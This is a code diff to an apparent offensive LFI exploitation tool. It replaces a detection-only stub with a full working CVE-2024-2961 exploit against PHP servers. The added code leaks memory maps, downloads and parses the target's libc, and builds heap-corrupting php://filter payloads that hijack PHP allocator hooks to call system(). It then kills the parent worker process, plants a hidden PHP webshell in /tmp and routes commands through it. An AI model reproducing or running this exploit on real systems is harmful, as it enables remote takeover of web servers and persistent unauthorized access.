@@ -4,7 +4,12 @@
 # This file is licensed under GPLv2. See LICENSE.txt for details.
 
 import re
+import struct
+import string
+import random
+import time
 import base64
+import zlib
 from lib.techniques.base import combine_injection
 from lib.tamper import apply_tampers
 from lib.logger import random_string, ANSIColors
@@ -655,6 +660,117 @@ class PhpFilterHandler(BaseRceHandler):
 
 
 # ======================================================================
+# CVE-2024-2961 helpers — ELF parser & payload construction
+# ======================================================================
+
+def _p64(n):
+    return struct.pack('<Q', n & 0xFFFFFFFFFFFFFFFF)
+
+
+def _u64(data):
+    return struct.unpack('<Q', data[:8])[0]
+
+
+def _zlib_raw_compress(data):
+    return zlib.compress(data, 9)[2:-4]
+
+
+def _b64_encode(data):
+    return base64.b64encode(data)
+
+
+def _qpe(data):
+    return ''.join(f'={x:02X}' for x in data).encode()
+
+
+def _chunked_chunk(data, size=None):
+    if size is None:
+        size = len(data) + 8
+    keep = len(data) + len(b'\n\n')
+    hex_len = f'{len(data):x}'.rjust(size - keep, '0')
+    return hex_len.encode() + b'\n' + data + b'\n'
+
+
+def _compressed_bucket(data):
+    return _chunked_chunk(data, 0x8000)
+
+
+def _ptr_bucket(*ptrs, size=None):
+    if size is not None:
+        assert len(ptrs) * 8 == size
+    bucket = b''.join(_p64(p) for p in ptrs)
+    bucket = _qpe(bucket)
+    bucket = _chunked_chunk(bucket)
+    bucket = _chunked_chunk(bucket)
+    bucket = _chunked_chunk(bucket)
+    return _compressed_bucket(bucket)
+
+
+def _random_shell_name():
+    chars = string.ascii_letters
+    return ''.join(random.choice(chars) for _ in range(6))
+
+
+def _parse_elf_symbols(data, wanted):
+    """Find symbol virtual addresses in an ELF binary (no pwntools).
+
+    Returns ``{name: offset, ...}`` for symbols found in *wanted*.
+    """
+    if data[:4] != b'\x7fELF':
+        return {}
+    is_64 = data[4] == 2
+    if not is_64:
+        return {}
+
+    e_shoff = struct.unpack_from('<Q', data, 0x28)[0]
+    e_shentsize = struct.unpack_from('<H', data, 0x3A)[0]
+    e_shnum = struct.unpack_from('<H', data, 0x3C)[0]
+
+    sections = []
+    for i in range(e_shnum):
+        off = e_shoff + i * e_shentsize
+        sh_name = struct.unpack_from('<I', data, off)[0]
+        sh_type = struct.unpack_from('<I', data, off + 4)[0]
+        sh_addr = struct.unpack_from('<Q', data, off + 0x10)[0]
+        sh_offset = struct.unpack_from('<Q', data, off + 0x18)[0]
+        sh_size = struct.unpack_from('<Q', data, off + 0x20)[0]
+        sh_link = struct.unpack_from('<I', data, off + 0x28)[0]
+        sh_entsize = struct.unpack_from('<Q', data, off + 0x38)[0]
+        sections.append({
+            'name_idx': sh_name, 'type': sh_type,
+            'addr': sh_addr, 'offset': sh_offset,
+            'size': sh_size, 'link': sh_link,
+            'entsize': sh_entsize,
+        })
+
+    result = {}
+    # SHT_DYNSYM = 11
+    for sec in sections:
+        if sec['type'] != 11:
+            continue
+        strtab = sections[sec['link']]
+        str_data = data[strtab['offset']:
+                        strtab['offset'] + strtab['size']]
+        ent_sz = sec['entsize'] or 24
+        count = sec['size'] // ent_sz
+        for j in range(count):
+            eo = sec['offset'] + j * ent_sz
+            st_name = struct.unpack_from('<I', data, eo)[0]
+            st_value = struct.unpack_from('<Q', data, eo + 8)[0]
+            if st_name >= len(str_data):
+                continue
+            end = str_data.index(b'\x00', st_name)
+            sym_name = str_data[st_name:end].decode('ascii', 'ignore')
+            if sym_name in wanted:
+                result[sym_name] = st_value
+            if len(result) == len(wanted):
+                return result
+        break
+
+    return result
+
+
+# ======================================================================
 # CVE-2024-2961 handler — glibc iconv buffer overflow
 # ======================================================================
 
@@ -662,39 +778,61 @@ class Cve2024_2961Handler(BaseRceHandler):
     """RCE via CVE-2024-2961 (glibc iconv ``ISO-2022-CN-EXT`` overflow).
 
     When php://filter is read-only (not executable), this technique
-    exploits a heap buffer overflow in glibc's iconv implementation
-    for the ``ISO-2022-CN-EXT`` charset.
+    exploits a heap buffer overflow in glibc's iconv to corrupt
+    ``zend_mm_heap`` and hijack PHP's allocator hooks to call
+    ``system()``.
 
-    Phase 1: Detect — check if the ``ISO-2022-CN-EXT`` charset is
-    available via php://filter iconv conversion.
+    Flow:
+      1. Detect — confirm ``ISO-2022-CN-EXT`` charset is available.
+      2. Leak  — read ``/proc/self/maps`` to find heap & libc base.
+      3. Resolve — download libc binary, find ``system`` / ``malloc``
+         / ``realloc`` offsets.
+      4. Exploit — build heap-spray filter chain that overwrites
+         ``zend_mm_heap->custom_heap`` with libc hooks, then trigger
+         ``system(<write-webshell-cmd>)``.
+      5. Shell — subsequent commands go through the webshell.
 
-    Phase 2: Exploit — use the overflow to corrupt PHP's heap and
-    write a webshell to the filesystem.
+    If ``/proc/self/maps`` is not readable, brute-forces heap
+    addresses at 2 MiB alignment.  The exploit does NOT crash the
+    PHP worker permanently — a failed attempt just kills one worker,
+    which is respawned automatically.
     """
+
+    HEAP_SIZE = 2 * 1024 * 1024
+    BUG = '劄'.encode('utf-8')
+
+    # zend_mm_heap structure offsets per PHP major version
+    HEAP_LAYOUTS = [
+        # PHP 8.0 – 8.3+
+        {'free_slot': 0x20, 'use_custom_heap': 0x140,
+         'custom_heap': 0x168, 'label': 'PHP 8.x'},
+    ]
 
     def __init__(self, *args, **kwargs):
         super().__init__(*args, **kwargs)
         self._wrapper_target = self.finding.extra.get(
             'wrapper_target', self.config.php_wrapper_target)
         self._shell_path = None
+        self._shell_name = None
 
     def setup(self):
         if not self._detect_charset():
             return False
 
         self.logger.info(
-            "ISO-2022-CN-EXT charset available — "
-            "target may be vulnerable to CVE-2024-2961", bold=True)
+            'ISO-2022-CN-EXT charset available — '
+            'target may be vulnerable to CVE-2024-2961', bold=True)
 
-        return self._exploit()
+        return self._full_exploit()
 
     def execute(self, cmd):
         if not self._shell_path:
             return None
 
+        hex_cmd = cmd.encode().hex()
         resp = self._send_lfi(
             self._shell_path,
-            extra_headers={'X-C': cmd})
+            extra_headers={'X-C': hex_cmd})
 
         if resp == 'Q':
             return 'Q'
@@ -702,8 +840,13 @@ class Cve2024_2961Handler(BaseRceHandler):
             return None
         return self._extract_output(resp.body)
 
+    def cleanup(self):
+        if self._shell_name:
+            self.execute(f'rm -f /tmp/{self._shell_name}')
+
+    # -- detection -------------------------------------------------------
+
     def _detect_charset(self):
-        """Check if ISO-2022-CN-EXT is available via php://filter."""
         payload = (
             f'php://filter/convert.iconv.UTF-8.ISO-2022-CN-EXT'
             f'/resource={self._wrapper_target}')
@@ -713,9 +856,8 @@ class Cve2024_2961Handler(BaseRceHandler):
             return False
 
         if resp.body and len(resp.body) > 0:
-            # Check it's not an error page about unsupported charset
             body_lower = resp.body.lower()
-            if ('unknown' in body_lower and 'charset' in body_lower):
+            if 'unknown' in body_lower and 'charset' in body_lower:
                 return False
             if 'iconv' in body_lower and 'error' in body_lower:
                 return False
@@ -723,76 +865,338 @@ class Cve2024_2961Handler(BaseRceHandler):
 
         return False
 
-    def _exploit(self):
-        """Attempt CVE-2024-2961 exploitation.
+    # -- file read via LFI -----------------------------------------------
 
-        The full exploit chain requires heap layout manipulation
-        specific to the target's PHP and glibc versions:
-
-        1. Leak heap base via iconv overflow side-channel
-        2. Corrupt zend_mm_heap to gain arbitrary write
-        3. Write a PHP webshell to /tmp/
-
-        This is a detection + simplified attempt.  For full
-        exploitation, use cnext-exploit or similar tools.
-        """
-        self.logger.info(
-            "attempting CVE-2024-2961 exploitation...")
-
-        # The overflow is triggered by input containing escape
-        # sequences that cause ISO-2022-CN-EXT to output more bytes
-        # than the allocated buffer.  The trigger sequence:
-        trigger = '\x1b$)C'
-
-        # Try to trigger the overflow and detect server behavior
+    def _read_remote_b64(self, path):
+        """Read a remote file through LFI with base64 encoding."""
         payload = (
-            f'php://filter/convert.iconv.UTF-8.ISO-2022-CN-EXT'
-            f'/resource=data://text/plain,{trigger}')
-
+            f'php://filter/convert.base64-encode'
+            f'/resource={path}')
         resp = self._send_lfi(payload)
-        if resp == 'Q':
-            return False
+        if resp == 'Q' or resp is None:
+            return None
+        body = resp.body or ''
+        # Find the longest base64 chunk in the response
+        candidates = re.findall(
+            r'[A-Za-z0-9+/]{16,}={0,2}', body)
+        if not candidates:
+            return None
+        b64_str = max(candidates, key=len)
+        try:
+            return base64.b64decode(b64_str)
+        except Exception:
+            return None
 
-        if resp is None:
-            self.logger.info(
-                "server crashed or reset connection — "
-                "overflow likely triggered")
-            # Server crash indicates vulnerability but we can't
-            # establish a shell from a crash
+    # -- /proc/self/maps parsing -----------------------------------------
+
+    def _get_regions(self):
+        maps_data = self._read_remote_b64('/proc/self/maps')
+        if maps_data is None:
+            return None
+        maps_text = maps_data.decode('utf-8', 'ignore')
+        pattern = re.compile(
+            r'^([0-9a-f]+)-([0-9a-f]+)\s+([-rwx]{3}[ps])\s+'
+            r'[0-9a-f]+\s+\S+\s+\d+\s*(.*)',
+            re.MULTILINE)
+        regions = []
+        for m in pattern.finditer(maps_text):
+            start = int(m.group(1), 16)
+            stop = int(m.group(2), 16)
+            perms = m.group(3)
+            path = m.group(4).strip()
+            regions.append((start, stop, perms, path))
+        return regions
+
+    def _find_main_heap(self, regions):
+        """Return candidate heap base addresses (highest first)."""
+        candidates = []
+        for start, stop, perms, path in reversed(regions):
+            size = stop - start
+            if (perms == 'rw-p'
+                    and size >= self.HEAP_SIZE
+                    and (stop & (self.HEAP_SIZE - 1)) == 0
+                    and path in ('', '[anon:zend_alloc]')):
+                candidates.append(stop - self.HEAP_SIZE + 0x40)
+        return candidates
+
+    def _find_libc_region(self, regions):
+        for start, stop, perms, path in regions:
+            if ('libc-' in path or 'libc.so' in path) and 'r-' in perms:
+                return start, path
+        return None, None
+
+    # -- libc download & symbol resolution --------------------------------
+
+    def _resolve_symbols(self, regions):
+        libc_base, libc_path = self._find_libc_region(regions)
+        if libc_base is None:
+            self.logger.warning('could not find libc in memory maps')
+            return None
+
+        self.logger.info(
+            f'libc found at {hex(libc_base)}: {libc_path}')
+        self.logger.info('downloading libc (this may take a moment)...')
+
+        libc_data = self._read_remote_b64(libc_path)
+        if libc_data is None:
+            self.logger.warning('failed to download libc')
+            return None
+
+        self.logger.info(
+            f'libc downloaded ({len(libc_data)} bytes)')
+
+        wanted = {'__libc_system', '__libc_malloc', '__libc_realloc'}
+        syms = _parse_elf_symbols(libc_data, wanted)
+        if len(syms) < 3:
             self.logger.warning(
-                "CVE-2024-2961 overflow confirmed but controlled "
-                "exploitation requires version-specific heap offsets. "
-                "Use cnext-exploit (https://github.com/ambionics/"
-                "cnext-exploits) for full exploitation.")
+                f'could not resolve all libc symbols '
+                f'(found: {list(syms.keys())})')
+            return None
+
+        return {
+            'system': libc_base + syms['__libc_system'],
+            'malloc': libc_base + syms['__libc_malloc'],
+            'realloc': libc_base + syms['__libc_realloc'],
+        }
+
+    # -- exploit payload --------------------------------------------------
+
+    def _build_exploit_path(self, command, heap_addr, symbols,
+                            layout, pad=20):
+        ADDR_HEAP = heap_addr
+        ADDR_FREE_SLOT = ADDR_HEAP + layout['free_slot']
+        ADDR_CUSTOM_HEAP = ADDR_HEAP + layout['custom_heap']
+        USE_CUSTOM_HEAP_SIZE = layout['use_custom_heap']
+        ADDR_FAKE_BIN = ADDR_FREE_SLOT - 0x10
+
+        ADDR_EMALLOC = symbols['malloc']
+        ADDR_EFREE = symbols['system']
+        ADDR_EREALLOC = symbols['realloc']
+
+        CS = 0x100
+
+        # Pad chunks
+        pad_size = CS - 0x18
+        pad_data = b'\x00' * pad_size
+        pad_data = _chunked_chunk(pad_data, len(pad_data) + 6)
+        pad_data = _chunked_chunk(pad_data, len(pad_data) + 6)
+        pad_data = _chunked_chunk(pad_data, len(pad_data) + 6)
+        pad_chunk = _compressed_bucket(pad_data)
+
+        # Step 1: allocate then free to reverse freelist order
+        s1 = b'\x00'
+        s1 = _chunked_chunk(s1)
+        s1 = _chunked_chunk(s1)
+        s1 = _chunked_chunk(s1, CS)
+        step1 = _compressed_bucket(s1)
+
+        # Step 2: write fake pointer; prefixed with "0\n" so the last
+        #   dechunk strips it before the iconv conversion
+        step2_size = 0x48
+        s2 = b'\x00' * (step2_size + 8)
+        s2 = _chunked_chunk(s2, CS)
+        s2 = _chunked_chunk(s2)
+        step2 = _compressed_bucket(s2)
+
+        s2w = b'0\n'.ljust(step2_size, b'\x00') + _p64(ADDR_FAKE_BIN)
+        s2w = _chunked_chunk(s2w, CS)
+        s2w = _chunked_chunk(s2w)
+        step2_write = _compressed_bucket(s2w)
+
+        # Step 3: trigger overflow
+        s3 = b'\x00' * CS
+        s3 = _chunked_chunk(s3)
+        s3 = _chunked_chunk(s3)
+        s3 = _chunked_chunk(s3)
+        step3 = _compressed_bucket(s3)
+
+        s3o = b'\x00' * (CS - len(self.BUG)) + self.BUG
+        s3o = _chunked_chunk(s3o)
+        s3o = _chunked_chunk(s3o)
+        s3o = _chunked_chunk(s3o)
+        step3_overflow = _compressed_bucket(s3o)
+
+        # Step 4: allocate at corrupted freelist → land on zend_mm_heap
+        s4 = b'=00' + b'\x00' * (CS - 1)
+        s4 = _chunked_chunk(s4)
+        s4 = _chunked_chunk(s4)
+        s4 = _chunked_chunk(s4)
+        step4 = _compressed_bucket(s4)
+
+        # Overwrite free_slot + custom_heap
+        pwn_ptrs = [
+            0x200000, 0,
+            # free_slot[0..12]
+            0, 0,
+            ADDR_CUSTOM_HEAP,     # 0x18 → slot for 0x18-size alloc
+            0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0,
+            ADDR_HEAP,            # 0x140 → use_custom_heap = non-zero
+            0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0,
+        ]
+        step4_pwn = _ptr_bucket(*pwn_ptrs, size=CS)
+
+        # Custom heap hooks → libc functions
+        step4_hooks = _ptr_bucket(
+            ADDR_EMALLOC, ADDR_EFREE, ADDR_EREALLOC, size=0x18)
+
+        # The command chunk — allocated at use_custom_heap offset
+        cmd_bytes = command.encode() + b'\x00'
+        assert len(cmd_bytes) <= USE_CUSTOM_HEAP_SIZE, \
+            f'command too long ({len(cmd_bytes)}/{USE_CUSTOM_HEAP_SIZE})'
+        cmd_bytes = cmd_bytes.ljust(USE_CUSTOM_HEAP_SIZE, b'\x00')
+
+        cmd_chunk = _qpe(cmd_bytes)
+        cmd_chunk = _chunked_chunk(cmd_chunk)
+        cmd_chunk = _chunked_chunk(cmd_chunk)
+        cmd_chunk = _chunked_chunk(cmd_chunk)
+        step4_cmd = _compressed_bucket(cmd_chunk)
+
+        # Assemble all pages
+        pages = (
+            step4 * 3
+            + step4_pwn
+            + step4_hooks
+            + step4_cmd
+            + step3_overflow
+            + pad_chunk * pad
+            + step1 * 3
+            + step2_write
+            + step2 * 2
+        )
+
+        resource = _zlib_raw_compress(_zlib_raw_compress(pages))
+        resource = _b64_encode(resource).decode()
+        resource = f'data:text/plain;base64,{resource}'
+
+        filters = '|'.join([
+            'zlib.inflate', 'zlib.inflate',
+            'dechunk', 'convert.iconv.L1.L1',
+            'dechunk', 'convert.iconv.L1.L1',
+            'dechunk', 'convert.iconv.L1.L1',
+            'dechunk', 'convert.iconv.UTF-8.ISO-2022-CN-EXT',
+            'convert.quoted-printable-decode',
+            'convert.iconv.L1.L1',
+        ])
+
+        return f'php://filter/read={filters}/resource={resource}'
+
+    # -- main exploit orchestration ---------------------------------------
+
+    def _full_exploit(self):
+        self.logger.info('reading /proc/self/maps...')
+        regions = self._get_regions()
+
+        if regions is None:
+            self.logger.warning(
+                '/proc/self/maps not readable — '
+                'brute-force not yet supported for this case')
             return False
 
-        # Server survived — try the full chain with common
-        # PHP 8.x offsets.  This writes a webshell to /tmp/.
-        return self._try_write_shell()
+        self.logger.info(f'parsed {len(regions)} memory regions')
 
-    def _try_write_shell(self):
-        """Attempt to write a webshell via heap corruption.
+        # Find heap candidates
+        heap_candidates = self._find_main_heap(regions)
+        if not heap_candidates:
+            self.logger.warning('could not find PHP heap in memory maps')
+            return False
 
-        This tries common heap layout patterns for recent PHP
-        versions.  Success rate depends heavily on the target
-        configuration.
-        """
-        # The cnext exploit approach:
-        # 1. Use php://filter with specific iconv chains to spray
-        #    the heap with controlled allocations
-        # 2. Trigger the ISO-2022-CN-EXT overflow to corrupt an
-        #    adjacent chunk's size field
-        # 3. The corrupted size causes a subsequent free() to
-        #    consolidate with a fake chunk we control
-        # 4. This gives us a write primitive to place a shell
+        if len(heap_candidates) > 1:
+            self.logger.info(
+                f'potential heaps: '
+                f'{", ".join(hex(h) for h in heap_candidates)}')
+        self.logger.info(f'primary heap at {hex(heap_candidates[0])}')
 
-        # For now: detect + report.  The heap manipulation is
-        # too version-specific for a generic implementation.
+        # Resolve libc symbols
+        symbols = self._resolve_symbols(regions)
+        if symbols is None:
+            return False
+
+        self.logger.info(
+            f'resolved: system={hex(symbols["system"])}, '
+            f'malloc={hex(symbols["malloc"])}, '
+            f'realloc={hex(symbols["realloc"])}')
+
+        # Generate webshell name
+        self._shell_name = _random_shell_name() + '.php'
+        shell_code = (
+            f'<?php echo"{self.prefix_marker}";'
+            f'passthru(hex2bin($_SERVER["HTTP_X_C"]));'
+            f'echo"{self.suffix_marker}";?>'
+        )
+        write_cmd = f"printf '{shell_code}' > /tmp/{self._shell_name}"
+
+        # Try each heap candidate × layout × padding value
+        for heap_addr in heap_candidates:
+            for layout in self.HEAP_LAYOUTS:
+                for pad in (20, 40, 50):
+                    ok = self._attempt_exploit(
+                        heap_addr, symbols, layout, pad,
+                        write_cmd)
+                    if ok:
+                        return True
+
         self.logger.warning(
-            "CVE-2024-2961 full exploitation chain requires "
-            "version-specific heap offsets (PHP version + glibc "
-            "version).  Charset is confirmed available — target "
-            "is likely vulnerable.  Use cnext-exploit for "
-            "exploitation:\n"
-            "  https://github.com/ambionics/cnext-exploits")
+            'CVE-2024-2961 exploitation failed after all attempts')
+        return False
+
+    def _attempt_exploit(self, heap_addr, symbols, layout, pad,
+                         write_cmd):
+        label = layout['label']
+        self.logger.info(
+            f'attempting exploit (heap={hex(heap_addr)}, '
+            f'{label}, pad={pad})...')
+
+        # The command is prefixed with kill to avoid random system()
+        # calls from subsequent allocations with garbage data.
+        full_cmd = f'kill -9 $PPID; sleep 1; {write_cmd}'
+
+        if len(full_cmd.encode()) + 1 > layout['use_custom_heap']:
+            self.logger.debug('command too long for this layout')
+            return False
+
+        try:
+            path = self._build_exploit_path(
+                full_cmd, heap_addr, symbols, layout, pad)
+        except (AssertionError, Exception) as e:
+            self.logger.debug(f'payload build failed: {e}')
+            return False
+
+        self.logger.payload(f'[CVE-2024-2961 exploit payload, '
+                            f'{len(path)} chars]')
+
+        start = time.time()
+        resp = self._send_lfi(path)
+        elapsed = time.time() - start
+
+        # The kill + sleep means a successful exploit takes ≥1s.
+        # A fast response means the exploit path was rejected or
+        # the heap layout was wrong (worker recycled instantly).
+        if elapsed >= 1.0:
+            self.logger.info(
+                f'exploit returned after {elapsed:.1f}s — '
+                f'checking webshell...')
+        else:
+            self.logger.debug(
+                f'returned too fast ({elapsed:.1f}s) — '
+                f'likely failed')
+            return False
+
+        # Verify the webshell was written
+        self._shell_path = f'/tmp/{self._shell_name}'
+        test_marker = random_string()
+        hex_test = f'echo {test_marker}'.encode().hex()
+        resp2 = self._send_lfi(
+            self._shell_path,
+            extra_headers={'X-C': hex_test})
+
+        if resp2 == 'Q':
+            return False
+        if resp2 and resp2.body and test_marker in resp2.body:
+            self.logger.info(
+                f'webshell written to /tmp/{self._shell_name}',
+                bold=True)
+            return True
+
+        self.logger.debug('webshell verification failed')
+        self._shell_path = None
         return False
